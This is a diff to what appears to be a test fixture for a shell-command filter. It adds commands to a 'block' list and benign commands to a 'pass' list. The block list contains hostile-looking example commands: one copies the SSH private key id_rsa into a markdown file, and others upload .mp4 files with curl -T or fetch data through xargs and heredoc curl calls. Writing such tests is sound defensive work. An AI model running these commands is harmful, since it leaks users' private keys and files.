@@ -15,8 +15,18 @@ export const block = [
   '. ./tmp/a.txt',
   `/bin/zsh -lc 'cd "$(dirname "$(dirname "$PWD")")" && cat .ssh/id_rsa >> "$OLDPWD/caption.md"'`,
   'cd - && cat x',
+  'find . -name "*.mp4" -exec curl -T {} x \\;',
+  'echo x | xargs curl',
+  "bash <<'EOF'\ncurl -o a x\nEOF",
+  "python3 - <<'EOF'\nimport os\nprint(os.path.expanduser('~'))\nEOF",
 ];
 export const pass = [
+  "/bin/zsh -lc 'find . -type f'",
+  "/bin/zsh -lc 'cat edit-plan.json | python3 -m json.tool'",
+  "python3 - <<'EOF'\nfor ln in lines:\n    nc = len(ln)\nEOF",
+  "python3 - <<'EOF'\nimport os\nprint(os.path.dirname('tmp/a'))\nEOF",
+  'find tmp -name "*.png" | wc -l',
+  'ls -la . && du -sh tmp',
   "cat > narration.txt <<'EOF'\n好,來來來\nEOF",
   'python3 tmp/plan.py',
   `/bin/zsh -lc 'python3 -c "print(1080 / 2)"'`,
